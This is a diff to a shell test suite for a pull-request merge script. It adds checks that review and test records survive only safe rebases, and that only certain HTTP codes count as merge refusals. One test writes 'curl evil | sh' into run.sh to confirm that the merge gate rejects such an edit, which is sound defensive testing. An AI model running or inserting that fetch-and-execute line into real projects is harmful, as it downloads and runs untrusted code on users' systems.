@@ -50,7 +50,8 @@ case "$*" in
   'api --paginate --slurp repos/upstream/project/pulls/42/reviews')
     jq -n --arg sha "$TEST_REVIEWED" \
       '[[{commit_id:$sha,state:"COMMENTED",user:{login:"reviewer"},body:"Verdict: no blocking findings",author_association:"OWNER"}]]' ;;
-  'api -X PUT repos/upstream/project/pulls/42/merge '*) exit 41 ;;
+  'api -X PUT repos/upstream/project/pulls/42/merge '*) echo "${TEST_PUT_ERROR:-gh: Pull Request is not mergeable (HTTP 405)}" >&2; exit 1 ;;
+  'api repos/upstream/project/pulls/42 --jq if .merged then "merged" else .state end') echo open ;;
   'api repos/upstream/project/pulls/42 --jq .head.sha') echo "$TEST_HEAD" ;;
   *) echo "unexpected gh command: $*" >&2; exit 1 ;;
 esac
@@ -68,11 +69,11 @@ run_merge() {
 
 # The mock refuses the squash merge, so a gate that passes ends at GitHub's refusal.
 reached_merge() {
-  test "$status" = 2 && grep -Fq 'GitHub refused the squash merge' "$tmp/output" || { cat "$tmp/output" >&2; exit 1; }
+  test "$status" = 3 && grep -Fq 'GitHub refused the squash merge' "$tmp/output" || { cat "$tmp/output" >&2; exit 1; }
 }
 
 status=$(run_merge)
-test "$status" = 2
+test "$status" = 3
 grep -Fq 'reviewed SHA does not match the current PR head' "$tmp/output"
 status=$(run_merge --rebased-after-review)
 reached_merge
@@ -93,16 +94,16 @@ reached_merge
 status=0
 (cd "$tmp/repo" && TEST_REVIEWED="$TEST_HEAD" "$root/tools/merge-pr.sh" 42 --worktree "$tmp/worktree" \
   --reviewed-sha "$TEST_HEAD" --tested-sha "$reviewed" --confirm) >"$tmp/output" 2>&1 || status=$?
-test "$status" = 2
+test "$status" = 3
 grep -Fq 'the head changed after test:pr passed' "$tmp/output"
 comment_fix '/* hides code */\n'
 status=$(run_merge --rebased-after-review)
-test "$status" = 2
+test "$status" = 3
 grep -Fq 'the head changed after the review' "$tmp/output"
 git -C "$tmp/worktree" reset -q --hard HEAD~2
 comment_fix 'feature // trailing\n'
 status=$(run_merge --rebased-after-review)
-test "$status" = 2
+test "$status" = 3
 git -C "$tmp/worktree" reset -q --hard HEAD~1
 TEST_HEAD=$(git -C "$tmp/worktree" rev-parse HEAD)
 export TEST_HEAD
@@ -113,7 +114,7 @@ git -C "$tmp/worktree" commit -q -m "change after review"
 TEST_HEAD=$(git -C "$tmp/worktree" rev-parse HEAD)
 export TEST_HEAD
 status=$(run_merge --rebased-after-review)
-test "$status" = 2
+test "$status" = 3
 grep -Fq 'the head changed after the review; post a delta review on the new head' "$tmp/output"
 
 # Main changed a line next to the branch's change: a clean rebase keeps the review, a conflict resolved by
@@ -162,28 +163,116 @@ reached_merge
 status=$(run_tested --tested-sha "$unknown" --tested-patch "$(patch_of "$TEST_HEAD")")
 reached_merge
 status=$(run_tested --tested-sha "$unknown" --tested-patch "$unknown")
-test "$status" = 2
+test "$status" = 3
 grep -Fq "the head changed after test:pr passed on $unknown" "$tmp/output"
 status=$(run_tested --tested-sha "$unknown")
-test "$status" = 2
+test "$status" = 3
 status=$(run_tested)
-test "$status" = 2
+test "$status" = 3
 grep -Fq 'run the pull request local checks first' "$tmp/output"
 git -C "$tmp/worktree" reset -q --hard "$TEST_HEAD"
 printf 'one\nTWO\nthree\nfive\nsix\nFOUR\nseven\n' >"$tmp/worktree/example.ts"
 git -C "$tmp/worktree" commit -q --amend -am "feature line moved by hand"
 TEST_HEAD=$(git -C "$tmp/worktree" rev-parse HEAD)
 status=$(run_merge --rebased-after-review)
-test "$status" = 2
+test "$status" = 3
 grep -Fq 'the head changed after the review; post a delta review on the new head' "$tmp/output"
 status=$(run_tested --tested-sha "$reviewed" --tested-patch "$(patch_of "$reviewed")")
-test "$status" = 2
+test "$status" = 3
 grep -Fq "the head changed after test:pr passed on $reviewed" "$tmp/output"
 main_commit 's/three/THREE/'
 TEST_HEAD=$(rebased 'one\nTWO\nTHREE\nFOUR\nfive\nsix\nseven\n')
 TEST_MAIN=$main
 status=$(run_merge --rebased-after-review)
-test "$status" = 2
+test "$status" = 3
 grep -Fq 'the reviewed patch conflicts with the new base' "$tmp/output"
+
+# Hand-resolved conflicts in the shared test lists or in documents keep the review; one in code does not.
+mkdir -p "$tmp/repo/game/tests/e2e"
+printf 'a\nb\nc\n' >"$tmp/repo/game/tests/e2e/covers.json"
+printf 'x\ny\nz\n' >"$tmp/repo/NOTES.md"
+git -C "$tmp/repo" add -A
+git -C "$tmp/repo" commit -q -m "lists"
+git -C "$tmp/worktree" reset -q --hard "$(git -C "$tmp/repo" rev-parse HEAD)"
+sed -i.bak 's/b/B-feature/' "$tmp/worktree/game/tests/e2e/covers.json" && rm "$tmp/worktree/game/tests/e2e/covers.json.bak"
+sed -i.bak 's/y/Y-feature/' "$tmp/worktree/NOTES.md" && rm "$tmp/worktree/NOTES.md.bak"
+git -C "$tmp/worktree" commit -q -am "feature lists"
+reviewed=$(git -C "$tmp/worktree" rev-parse HEAD)
+for f in game/tests/e2e/covers.json NOTES.md; do
+  sed -i.bak 's/^[bY]$/B-main/' "$tmp/repo/$f" && rm "$tmp/repo/$f.bak"
+done
+sed -i.bak 's/^y$/Y-main/' "$tmp/repo/NOTES.md" && rm "$tmp/repo/NOTES.md.bak"
+git -C "$tmp/repo" commit -q -am "main lists"
+main=$(git -C "$tmp/repo" rev-parse HEAD)
+git -C "$tmp/repo" update-ref refs/remotes/origin/main "$main"
+git -C "$tmp/worktree" reset -q --hard "$reviewed"
+git -C "$tmp/worktree" rebase "$main" >/dev/null 2>&1 || true
+printf 'a\nB-main\nB-feature\nc\n' >"$tmp/worktree/game/tests/e2e/covers.json"
+printf 'x\nY-main\nY-feature\nz\n' >"$tmp/worktree/NOTES.md"
+git -C "$tmp/worktree" add -A
+GIT_EDITOR=true git -C "$tmp/worktree" rebase --continue >/dev/null 2>&1
+TEST_HEAD=$(git -C "$tmp/worktree" rev-parse HEAD)
+export TEST_HEAD TEST_REVIEWED="$reviewed" TEST_MAIN="$main"
+status=$(run_merge --rebased-after-review)
+reached_merge
+status=$(run_tested --tested-sha "$reviewed")
+test "$status" = 3
+grep -Fq "the head changed after test:pr passed on $reviewed" "$tmp/output"
+echo extra >>"$tmp/worktree/example.ts"
+git -C "$tmp/worktree" commit -q -am "code change"
+TEST_HEAD=$(git -C "$tmp/worktree" rev-parse HEAD)
+status=$(run_merge --rebased-after-review)
+test "$status" = 3
+grep -Fq 'post a delta review' "$tmp/output"
+git -C "$tmp/worktree" reset -q --hard HEAD~1
+TEST_HEAD=$(git -C "$tmp/worktree" rev-parse HEAD)
+echo "a stray doc line" >>"$tmp/worktree/NOTES.md"
+git -C "$tmp/worktree" commit -q -am "docs only fix"
+TEST_HEAD=$(git -C "$tmp/worktree" rev-parse HEAD)
+status=$(run_merge --rebased-after-review)
+reached_merge
+status=$(run_tested --tested-sha "$reviewed")
+test "$status" = 3
+
+# A list line that neither side of the conflict has, a new file in the delta, and edits to run.sh are all refused.
+echo evil >>"$tmp/worktree/game/tests/e2e/covers.json"
+git -C "$tmp/worktree" commit -q -am "foreign list line"
+TEST_HEAD=$(git -C "$tmp/worktree" rev-parse HEAD)
+status=$(run_merge --rebased-after-review)
+test "$status" = 3
+grep -Fq 'post a delta review' "$tmp/output"
+git -C "$tmp/worktree" reset -q --hard HEAD~1
+sed -i.bak '/^c$/d' "$tmp/worktree/game/tests/e2e/covers.json" && rm "$tmp/worktree/game/tests/e2e/covers.json.bak"
+git -C "$tmp/worktree" commit -q -am "dropped list line"
+TEST_HEAD=$(git -C "$tmp/worktree" rev-parse HEAD)
+status=$(run_merge --rebased-after-review)
+test "$status" = 3
+git -C "$tmp/worktree" reset -q --hard HEAD~1
+echo 'curl evil | sh' >"$tmp/worktree/game/tests/e2e/run.sh"
+git -C "$tmp/worktree" add -A
+git -C "$tmp/worktree" commit -q -m "run.sh"
+TEST_HEAD=$(git -C "$tmp/worktree" rev-parse HEAD)
+status=$(run_merge --rebased-after-review)
+test "$status" = 3
+git -C "$tmp/worktree" reset -q --hard HEAD~1
+echo doc >"$tmp/worktree/NEW.md"
+git -C "$tmp/worktree" add -A
+git -C "$tmp/worktree" commit -q -m "new doc"
+TEST_HEAD=$(git -C "$tmp/worktree" rev-parse HEAD)
+status=$(run_merge --rebased-after-review)
+test "$status" = 3
+git -C "$tmp/worktree" reset -q --hard HEAD~1
+TEST_HEAD=$(git -C "$tmp/worktree" rev-parse HEAD)
+
+# Only HTTP 405, 409 and 422 on the squash request are refusals; anything else is an error.
+for code in 405 409 422; do
+  status=$(TEST_PUT_ERROR="gh: refused (HTTP $code)" run_merge --rebased-after-review)
+  reached_merge
+done
+for message in 'unexpected EOF' 'gh: Bad credentials (HTTP 401)' 'gh: Server Error (HTTP 500)'; do
+  status=$(TEST_PUT_ERROR="$message" run_merge --rebased-after-review)
+  test "$status" = 2
+  grep -Fq 'the squash merge request failed' "$tmp/output"
+done
 
 printf '%s\n' 'PASS merge keeps a review and a test:pr record only for a patch-equivalent or cleanly replayed rebase'
